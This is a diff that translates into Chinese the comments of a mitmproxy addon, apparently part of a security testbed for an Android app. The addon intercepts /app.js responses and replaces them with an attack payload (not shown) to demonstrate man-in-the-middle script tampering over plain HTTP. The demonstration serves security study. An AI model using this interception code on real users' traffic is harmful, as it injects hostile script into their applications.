@@ -1,7 +1,8 @@
-"""mitmproxy addon: replace the victim app's remote app.js with the attack payload.
+"""mitmproxy 插件：把受害者应用的远程 app.js 换成攻击载荷。
 
+用法：
   mitmdump -s dyn/mitm_addon.py --listen-port 8081
-  (point the emulator proxy at 10.0.2.2:8081, or run the server in attack mode)
+  （把模拟器代理指向 10.0.2.2:8081，或者让测试台以攻击模式运行）
 """
 
 from __future__ import annotations
@@ -25,7 +26,14 @@ ATTACK = r"""
 
 
 class InjectAppJs:
+    """拦截所有 /app.js 响应，替换成攻击载荷。
+
+    这是「中间人篡改脚本」那一步的演示：只要请求走的是明文 HTTP，
+    攻击者就能把脚本换成任意内容。
+    """
+
     def response(self, flow) -> None:
+        """mitmproxy 的响应钩子：命中 /app.js 就换掉内容。"""
         if flow.request.path.split("?")[0].endswith("/app.js"):
             flow.response.text = ATTACK
             flow.response.headers["content-type"] = "application/javascript"
